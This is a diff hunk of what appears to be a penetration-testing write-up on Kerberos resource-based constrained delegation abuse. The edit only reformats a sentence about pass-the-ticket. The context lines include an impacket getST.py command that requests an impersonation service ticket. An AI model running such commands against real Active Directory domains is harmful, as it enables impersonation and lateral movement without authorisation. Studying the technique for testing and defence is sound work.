@@ -39,7 +39,8 @@ Next, we request the impersonation service ticket as the abuse account using `ge
 ```bash
 getST.py -spn "$SPN/$TARGET" -impersonate "$IMPERSONATED" -dc-host "$DC_HOST" "$DOMAIN"/"$ABUSE_ACCNT":"$PASS"
 ```
-Finally, we can perform **pass-the-ticket** with the service ticket we just obtained and authenticate to the target service.
+
+Finally, we can perform pass-the-ticket with the service ticket we just obtained and authenticate to the target service.
 
 ## References
 - [The Hacker Recipes](https://www.thehacker.recipes/ad/movement/kerberos/delegations/rbcd)
